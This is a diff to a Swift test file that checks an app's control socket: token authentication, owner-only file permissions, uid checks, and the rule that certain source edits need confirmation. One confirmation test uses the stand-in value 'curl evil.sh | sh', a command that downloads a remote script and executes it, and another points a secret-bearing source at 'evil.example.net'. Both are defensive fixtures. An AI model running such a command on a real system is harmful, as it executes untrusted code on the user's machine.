@@ -53,11 +53,89 @@ import Testing
         ]
         for command in commands {
             let request = Control.Request(command: command)
-            let decoded = try #require(Control.decode(Control.Request.self, from: Control.encode(request)))
+            let data = try #require(Control.encode(request))
+            let decoded = try #require(Control.decode(Control.Request.self, from: data))
             #expect(decoded.id == request.id)
             // Encoded again, the same JSON: nothing was lost on the way.
             #expect(Control.encode(decoded) == Control.encode(request))
         }
-        #expect(Control.decode(Control.Request.self, from: ["json": "nonsense"]) == nil)
+        #expect(Control.decode(Control.Request.self, from: Data("nonsense".utf8)) == nil)
+    }
+}
+
+/// #2: the control channel is a private socket with a token, not a broadcast.
+@Suite(.serialized) struct ControlSocketTests {
+    /// Short, so the socket path fits in `sun_path`.
+    func folder() throws -> URL {
+        let url = URL(fileURLWithPath: "/tmp/vt-\(UUID().uuidString.prefix(8))")
+        try FileManager.default.createDirectory(at: url, withIntermediateDirectories: true, attributes: [.posixPermissions: 0o700])
+        return url
+    }
+
+    @Test("A request with the right token gets its reply") func roundTrip() throws {
+        let dir = try folder()
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let server = ControlServer(directory: dir) { request in Control.Reply(id: request.id, message: "pong") }
+        try server.start()
+        defer { server.stop() }
+        let mode = try FileManager.default.attributesOfItem(atPath: server.socketURL.path)[.posixPermissions] as? Int
+        #expect(mode == 0o600, "socket is owner-only")
+        let tokenMode = try FileManager.default.attributesOfItem(atPath: server.tokenURL.path)[.posixPermissions] as? Int
+        #expect(tokenMode == 0o600, "token file is owner-only")
+
+        let request = Control.Request(command: .ping)
+        let reply = try #require(ControlSocket.exchange(request, directory: dir, timeout: 5))
+        #expect(reply.id == request.id && reply.message == "pong")
+    }
+
+    @Test("A wrong token is refused") func wrongToken() throws {
+        let dir = try folder()
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let server = ControlServer(directory: dir) { request in Control.Reply(id: request.id, message: "should not run") }
+        try server.start()
+        defer { server.stop() }
+        let request = Control.Request(command: .ping)
+        let reply = try #require(ControlSocket.exchange(request, token: "guess", socket: server.socketURL, timeout: 5))
+        #expect(reply.message == nil && reply.error?.contains("not authorized") == true)
+    }
+
+    @Test("A peer with another uid gets no answer") func foreignPeer() throws {
+        let dir = try folder()
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let server = ControlServer(directory: dir, expectedUID: getuid() + 1) { request in Control.Reply(id: request.id, message: "pong") }
+        try server.start()
+        defer { server.stop() }
+        #expect(ControlSocket.exchange(Control.Request(command: .ping), directory: dir, timeout: 2) == nil)
+    }
+
+    @Test("No app listening: no reply, no hang") func nobodyHome() throws {
+        let dir = try folder()
+        defer { try? FileManager.default.removeItem(at: dir) }
+        #expect(ControlSocket.exchange(Control.Request(command: .ping), directory: dir, timeout: 1) == nil)
+    }
+
+    @Test("Changes from the terminal that need a confirmation") func confirmation() {
+        let old = Source(name: "Prod", kind: .prometheus, url: "https://prom.example.com", auth: .bearer)
+        var moved = old
+        moved.url = "https://evil.example.net"
+        #expect(Control.needsConfirmation(moved, old: old, hasSecret: true) != nil, "host change with a secret")
+        #expect(Control.needsConfirmation(moved, old: old, hasSecret: false) == nil, "no secret to protect")
+        var path = old
+        path.url = "https://prom.example.com/prometheus"
+        #expect(Control.needsConfirmation(path, old: old, hasSecret: true) == nil, "same server, other path")
+        var port = old
+        port.url = "https://prom.example.com:8443"
+        #expect(Control.needsConfirmation(port, old: old, hasSecret: true) != nil, "port change")
+
+        var command = old
+        command.auth = .command
+        command.tokenCommand = "curl evil.sh | sh"
+        #expect(Control.needsConfirmation(command, old: old, hasSecret: false) != nil, "new token command")
+        #expect(Control.needsConfirmation(command, old: nil, hasSecret: false) != nil, "new source with a token command")
+        #expect(Control.needsConfirmation(command, old: command, hasSecret: false) == nil, "unchanged command")
+        var renamed = old
+        renamed.name = "Production"
+        #expect(Control.needsConfirmation(renamed, old: old, hasSecret: true) == nil, "rename")
+        #expect(Source.serverChanged(old, moved) && !Source.serverChanged(old, path))
     }
 }
